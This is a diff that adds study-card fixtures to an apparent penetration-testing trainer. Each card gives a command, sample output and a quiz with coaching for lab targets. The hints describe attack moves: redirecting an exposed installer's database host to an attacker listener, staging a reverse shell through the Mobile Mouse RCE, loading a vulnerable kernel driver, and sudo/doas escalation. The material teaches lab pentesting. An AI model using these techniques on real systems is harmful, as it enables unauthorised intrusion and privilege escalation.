+        sf["recon-irc"] = {"why":"IRC daemons close silent netcat sockets when PING registration challenges go unanswered. A minimal socket script completing NICK/USER/PONG captures banners and channel topics containing service clues.","cmd":"python3 irc_probe.py --host 192.0.2.10 --port 6667","tool":"python3","output":":irc.lab.internal 004 probe irc.lab.internal InspIRCd-3.0\n:irc.lab.internal 332 probe #ops :Aux admin service on port 8765","signal":":irc.lab.internal 004 probe irc.lab.internal InspIRCd-3.0","teach":"Answering server PING tokens immediately exposes topic hints (332) and active nicknames (353).","situation":"Nmap finds TCP 6667 open with an IRC banner. Which move enumerates server version, topics, and channels?","choices":["recon-irc","nmap-udp-top","recon-smb-anon","recon-web-triage"],"coach":{"nmap-udp-top":"Enumerating the live TCP 6667 IRC service yields direct banner and topic clues first.","recon-smb-anon":"Port 6667 is IRC, not SMB.","recon-web-triage":"Port 6667 speaks the IRC protocol rather than HTTP."}};
+        sf["remote-binary-artifact-triage"] = {"why":"Downloaded executables and DLLs from FTP or webshares frequently embed hardcoded credentials, internal virtual hosts, and API routes in UTF-16LE wide strings or .NET metadata.","cmd":"file helper.exe && strings -a -el -n 6 helper.exe","tool":"strings","output":"helper.exe: PE32+ executable\nhttp://portal.lab.internal/login\nsvc_sync:Autumn2026!","signal":"helper.exe: PE32+ executable","teach":"Windows PE and .NET executables encode literals in UTF-16LE, so combining strings -el, floss, and ilspycmd surfaces clues plain ASCII strings misses.","situation":"Anonymous FTP yields a custom compiled Windows executable helper.exe. What is the first static triage move?","choices":["remote-binary-artifact-triage","nmap-udp-top","recon-smb-anon","recon-web-triage"],"coach":{"nmap-udp-top":"Inspect the recovered executable locally before running noisy UDP scans.","recon-smb-anon":"Triage the discovered binary file for embedded credentials first.","recon-web-triage":"Port 80 triage does not parse downloaded PE/.NET binaries."}};
+        sf["web-installer-setup-abuse"] = {"why":"Unremoved /install/ setup scripts often reveal writable configuration paths, allow redirecting database queries to capture existing credentials, or permit creating a privileged application admin.","cmd":"curl -skL -D - 'http://192.0.2.10/install/' | head -n 40","tool":"curl","output":"HTTP/1.1 200 OK\n<title>Setup Wizard</title>\n<form action=\"/install/index.php\" method=\"post\">","signal":"HTTP/1.1 200 OK","teach":"Check exposed setup wizard fields and headers before modifying configuration state; redirecting db_host to an attacker listener can leak existing secrets.","situation":"Directory fuzzing returns HTTP 200 on /install/index.php exposing a setup wizard. What is the next move?","choices":["web-installer-setup-abuse","vhost-discovery","content-discovery","web-access-blocked"],"coach":{"vhost-discovery":"You already found an exposed setup endpoint to inspect.","content-discovery":"Verify the discovered setup wizard before running wider brute-forcing.","web-access-blocked":"The endpoint responded HTTP 200 OK cleanly."}};
+  })(OBOL.STUDY_FIXTURES);
+
+  // === STAGE3B_FIXTURES_START ===
+  ;(function (sf) {
+    if (!sf) return;
+    var s3b = {
+    "mobile-mouse-rce": {
+          "why": "Mobile Mouse Server 3.6.0.4 listening on port 9099 accepts unauthenticated TCP control packets and keyboard input simulation, allowing remote download and execution of an HTTP-hosted binary as the logged-in desktop user.",
+          "cmd": "nc -nv {{target}} 9099",
+          "tool": "python3",
+          "output": "PORT STATE SERVICE VERSION\n9099/tcp open unknown\n| Server: Mobile Mouse Server",
+          "signal": "Mobile Mouse Server",
+          "teach": "Mobile Mouse (:9099) differs from WiFi Mouse (:1978) in wire protocol. Stage reverse.exe over HTTP and trigger the patched CVE-2023-31902 Python client.",
+          "situation": "Nmap detects Mobile Mouse Server listening on TCP port 9099. Which move exploits it for a Windows desktop shell?",
+          "choices": [
+                "mobile-mouse-rce",
+                "wifi-mouse-rce",
+                "online-brute-rdp",
+                "recon-vnc"
+          ],
+          "coach": {
+                "wifi-mouse-rce": "WiFi Mouse targets port 1978 with an incompatible wire protocol; use mobile-mouse-rce for port 9099.",
+                "online-brute-rdp": "No login gate protects Mobile Mouse 3.6.0.4 on port 9099.",
+                "recon-vnc": "Port 9099 belongs to Mobile Mouse Server, not VNC."
+          }
+    },
+    "seloaddriver-abuse": {
+        "why": "SeLoadDriverPrivilege allows an unprivileged user holding the token privilege to load a signed vulnerable driver into kernel space via HKCU registry keys and NtLoadDriver.",
+        "cmd": "whoami /priv | findstr /i SeLoadDriverPrivilege",
+        "tool": "cmd",
+        "output": "SeLoadDriverPrivilege     Load and unload device drivers              Enabled",
+        "signal": "SeLoadDriverPrivilege",
+        "teach": "When SeLoadDriverPrivilege is held on a non-HVCI Windows host, loading Capcom.sys or an equivalent signed vulnerable driver provides kernel read/write and a SYSTEM token.",
+        "situation": "winPEAS shows SeLoadDriverPrivilege Enabled for your local service user. Which move handles driver-load escalation?",
+        "choices": [
+            "seloaddriver-abuse",
+            "seimpersonate",
+            "sebackup-serestore-abuse",
+            "alwaysinstallelevated"
+        ],
+        "coach": {
+            "seimpersonate": "SeImpersonate uses potato COM/pipe abuse, whereas here the active token privilege is SeLoadDriverPrivilege.",
+            "sebackup-serestore-abuse": "Backup/Restore privileges target SAM/SYSTEM/NTDS and file writes, not kernel drivers.",
+            "alwaysinstallelevated": "No MSI installer registry keys are set."
+        }
+    },
+    "windows-custom-script-triage": {
+        "why": "WinPEAS often discovers non-default .ps1 or .bat scripts referenced by tasks or directories. Inspecting ACLs and contents confirms whether the script is writable or leaks hardcoded passwords.",
+        "cmd": "icacls \"C:\\Scripts\\rotate.ps1\" & type \"C:\\Scripts\\rotate.ps1\"",
+        "tool": "icacls",
+        "output": "C:\\Scripts\\rotate.ps1 BUILTIN\\Users:(I)(M)\n# Weekly cleanup\n$cred = \"SvcPass2026!\"",
+        "signal": "BUILTIN\\Users:(I)(M)",
+        "teach": "Checking permissions and file body together immediately reveals writable scheduled task targets and embedded script credentials.",
+        "situation": "WinPEAS flags a custom script C:\\Scripts\\rotate.ps1. What is the clean first verification step?",
+        "choices": [
+            "windows-custom-script-triage",
+            "seimpersonate",
+            "dpapi-secrets",
+            "uac-bypass"
+        ],
+        "coach": {
+            "seimpersonate": "Verify permissions and callers of the discovered script before chasing unrelated token potatoes.",
+            "dpapi-secrets": "Inspect the flagged custom script first for direct write ACLs or cleartext secrets.",
+            "uac-bypass": "No medium-integrity local administrator UAC session is present."
+        }
+    },
+    "windows-custom-binary-triage": {
+        "why": "Custom .exe and .NET services outside C:\\Windows often reveal writable folders, insecure Process.Start calls, or hardcoded credentials when inspected with icacls, UTF-16LE string scans, and ilspycmd.",
+        "cmd": "powershell -NoP -Ep Bypass -c \"icacls 'C:\\Apps\\worker.exe'; icacls (Split-Path 'C:\\Apps\\worker.exe' -Parent)\"",
+        "tool": "icacls",
+        "output": "C:\\Apps\\worker.exe NT AUTHORITY\\SYSTEM:(I)(F)\nC:\\Apps BUILTIN\\Users:(I)(AD)",
+        "signal": "C:\\Apps BUILTIN\\Users:(I)(AD)",
+        "teach": "Even when an .exe itself is read-only, write access on its parent folder allows phantom DLL hijacking, and ilspycmd exposes managed .NET source code directly.",
+        "situation": "WinPEAS surfaces a custom non-Microsoft service binary C:\\Apps\\worker.exe. Which card triages both ACLs and .NET/binary internals?",
+        "choices": [
+            "windows-custom-binary-triage",
+            "alwaysinstallelevated",
+            "sebackup-serestore-abuse",
+            "windows-old-hives"
+        ],
+        "coach": {
+            "alwaysinstallelevated": "MSI policy keys have not been detected.",
+            "sebackup-serestore-abuse": "No backup or restore privilege was reported.",
+            "windows-old-hives": "No C:\\Windows.old backup hives are present."
+        }
+    },
+    "doas-abuse": {
+        "why": "On OpenBSD, Alpine, and hardened Debian hosts using OpenDoas instead of sudo, /etc/doas.conf permit nopass rules provide immediate root or target-user command execution.",
+        "cmd": "cat /etc/doas.conf",
+        "tool": "sh",
+        "output": "permit nopass dev as root cmd /usr/bin/less",
+        "signal": "permit nopass dev as root",
+        "teach": "doas -u root /usr/bin/less executes with root privilege just like sudo rules, while running sudo on a doas-only host fails.",
+        "situation": "linpeas discovers permit nopass dev as root in /etc/doas.conf. Which card executes this escalation path?",
+        "choices": [
+            "doas-abuse",
+            "sudo-abuse",
+            "suid-gtfobins",
+            "docker-socket"
+        ],
+        "coach": {
+            "sudo-abuse": "This system configures privileges through /etc/doas.conf rather than sudoers.",
+            "suid-gtfobins": "Use the permitted doas rule directly.",
+            "docker-socket": "No docker group membership is active."
+        }
+    },
+    "sudo-third-party-automation": {
+        "why": "Sudo entries permitting third-party automation and backup binaries such as ansible-playbook, borg, restic, and composer bypass standard GTFOBins one-liners and need dedicated playbooks, hooks, or RSH payloads.",
+        "cmd": "sudo -l",
+        "tool": "sh",
+        "output": "(ALL) NOPASSWD: /usr/bin/ansible-playbook",
+        "signal": "(ALL) NOPASSWD: /usr/bin/ansible-playbook",
+        "teach": "Treat third-party DevOps and backup tools as native code execution engines (YAML playbooks for Ansible, composer.json hooks, or --rsh/sftp.command for Borg/Restic) instead of binary string dumps.",
+        "situation": "sudo -l shows (ALL) NOPASSWD: /usr/bin/ansible-playbook. Which Move Card runs the matching escalation payload?",
+        "choices": [
+            "sudo-third-party-automation",
+            "linux-custom-binary-triage",
+            "capabilities",
+            "lxc-lxd-escape"
+        ],
+        "coach": {
+            "linux-custom-binary-triage": "/usr/bin/ansible-playbook is a standard automation engine governed by sudo, not an unknown custom ELF.",
+            "capabilities": "No POSIX file capabilities were listed.",
+            "lxc-lxd-escape": "The user is not in the lxd group."
+        }
+    },
+    "custom-script-triage": {
+        "why": "linpeas and pspy frequently surface non-stock .sh and .py automation scripts under /opt or /var. Inspecting permissions, crontabs, systemd callers, and imports quickly proves cron writability, PATH hijack, or PYTHONPATH abuse.",
+        "cmd": "ls -lad /opt/jobs /opt/jobs/sync.sh && cat /opt/jobs/sync.sh",
+        "tool": "sh",
+        "output": "drwxr-xr-x 2 root root 4096 Nov 10 09:00 /opt/jobs\n-rwxrwxr-x 1 root ops 112 Nov 10 09:00 /opt/jobs/sync.sh\n#!/bin/sh\ntar cf /tmp/b.tar *",
+        "signal": "-rwxrwxr-x 1 root ops 112 Nov 10 09:00 /opt/jobs/sync.sh",
+        "teach": "One inspection paste checks directory/script ACLs, relative binary invocations, and Python imports to promote cron-abuse or retire safe scripts in one step.",
+        "situation": "linpeas lists a non-stock writable script /opt/jobs/sync.sh. Which triage card verifies its permissions and callers?",
+        "choices": [
+            "custom-script-triage",
+            "linux-kernel-exploit",
+            "suid-gtfobins",
+            "docker-socket"
+        ],
+        "coach": {
+            "linux-kernel-exploit": "Verify writable automation scripts before risking unstable kernel exploits.",
+            "suid-gtfobins": "No SUID GTFOBin exploit applies to a custom shell script.",
+            "docker-socket": "No docker group membership is active."
+        }
+    }
+};
+    Object.keys(s3b).forEach(function (k) { sf[k] = s3b[k]; });
+  })(OBOL.STUDY_FIXTURES);
+  // === STAGE3B_FIXTURES_END ===
 })(typeof globalThis !== 'undefined' ? globalThis : this);
